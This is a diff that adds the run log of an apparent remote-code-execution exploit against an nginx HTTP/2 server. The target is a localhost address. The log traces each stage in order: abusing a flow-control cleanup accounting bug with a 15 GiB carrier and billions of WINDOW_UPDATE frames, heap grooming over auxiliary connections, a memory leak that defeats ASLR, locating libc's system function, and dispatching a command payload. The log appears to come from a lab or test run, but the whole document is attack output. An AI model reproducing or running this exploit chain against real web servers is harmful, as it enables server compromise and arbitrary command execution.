@@ -1,0 +1,50 @@
+15:49:29 INFO starting exploit: target=https://127.0.0.1:19445 profile=golden-nginx-1.31.8-debian13-amd64 candidate_profiles=1 command_bytes=20
+15:49:29 INFO TLS connected: version=TLSv1.3 cipher=TLS_AES_256_GCM_SHA384 ALPN=h2
+15:49:29 INFO starting in-band HTTP/2 target profiling and window setup
+15:49:29 INFO runtime HTTP profile: resource=896 initial=2 probes + 71 full + 127 ranged bytes max_concurrent=128 candidates=golden-nginx-1.31.8-debian13-amd64
+15:49:30 INFO initial HTTP/2 connection window exhausted
+15:49:30 INFO triggering cleanup accounting bug: bootstrap_bytes=7340032 TLS_KeyUpdates=262144
+15:50:10 INFO vulnerable cleanup observed: target streams reset after public-byte release
+15:50:10 INFO final TLS key synchronized; bulk window schedule can begin
+15:50:11 INFO sending fixed flood-budget carrier: 15.00 GiB plaintext
+15:50:22 INFO fixed carrier progress: 7% (1.00 GiB sent)
+15:50:33 INFO fixed carrier progress: 13% (2.00 GiB sent)
+15:50:44 INFO fixed carrier progress: 20% (3.00 GiB sent)
+15:50:54 INFO fixed carrier progress: 27% (4.00 GiB sent)
+15:51:04 INFO fixed carrier progress: 33% (5.00 GiB sent)
+15:51:14 INFO fixed carrier progress: 40% (6.00 GiB sent)
+15:51:24 INFO fixed carrier progress: 47% (7.00 GiB sent)
+15:51:34 INFO fixed carrier progress: 53% (8.00 GiB sent)
+15:51:44 INFO fixed carrier progress: 60% (9.00 GiB sent)
+15:51:53 INFO fixed carrier progress: 67% (10.00 GiB sent)
+15:52:03 INFO fixed carrier progress: 73% (11.00 GiB sent)
+15:52:14 INFO fixed carrier progress: 80% (12.00 GiB sent)
+15:52:25 INFO fixed carrier progress: 87% (13.00 GiB sent)
+15:52:36 INFO fixed carrier progress: 93% (14.00 GiB sent)
+15:52:46 INFO fixed carrier progress: 100% (15.00 GiB sent)
+15:52:46 INFO fixed carrier complete: 15.00 GiB in 155.02s
+15:52:46 INFO replaying 8589934593 legal WINDOW_UPDATE frames across 96 owners
+15:53:21 INFO WINDOW_UPDATE replay: 9% (9/96 tranches)
+15:53:54 INFO WINDOW_UPDATE replay: 19% (18/96 tranches)
+15:54:28 INFO WINDOW_UPDATE replay: 28% (27/96 tranches)
+15:55:01 INFO WINDOW_UPDATE replay: 38% (36/96 tranches)
+15:55:36 INFO WINDOW_UPDATE replay: 47% (45/96 tranches)
+15:56:09 INFO WINDOW_UPDATE replay: 56% (54/96 tranches)
+15:56:43 INFO WINDOW_UPDATE replay: 66% (63/96 tranches)
+15:57:16 INFO WINDOW_UPDATE replay: 75% (72/96 tranches)
+15:57:50 INFO WINDOW_UPDATE replay: 84% (81/96 tranches)
+15:58:24 INFO WINDOW_UPDATE replay: 94% (90/96 tranches)
+15:58:45 INFO WINDOW_UPDATE replay: 100% (96/96 tranches)
+15:58:46 INFO wrapped flow-control distance reached; tailored increment=0x7fffc0d5
+15:58:46 INFO opening 16 auxiliary allocator connections
+15:58:49 INFO auxiliary connections ready: 16
+15:58:49 INFO preparing profiled heap layout and reclaim candidates
+15:58:53 INFO profiled B/C heap layout is ready
+15:58:54 INFO heap source and overwrite target allocated; triggering copy
+15:58:56 INFO captured 14393-byte memory disclosure; resolving ASLR
+15:58:56 INFO ASLR resolved: profile=golden-nginx-1.31.8-debian13-amd64 H=0x5ac8f3150da0 nginx=0x5ac8ea69e840 libc=0x70ce5ece5000
+15:58:56 INFO B-free barrier observed; releasing 16 reclaim candidates
+15:58:56 INFO reclaim completed; dispatching C cleanup callback
+15:59:03 INFO address-directed libc symbols resolved in-band: libc=0x70ce5ece5000 system=0x70ce5ed38090
+15:59:04 INFO late target-owned execution record installed; releasing final response byte
+15:59:06 INFO payload dispatched in 576.97s: H=0x5ac8f3150da0 nginx=0x5ac8ea69e840 libc=0x70ce5ece5000 profile=golden-nginx-1.31.8-debian13-amd64 plaintext=119.02 GiB auxiliaries=16; use an external command oracle to confirm execution
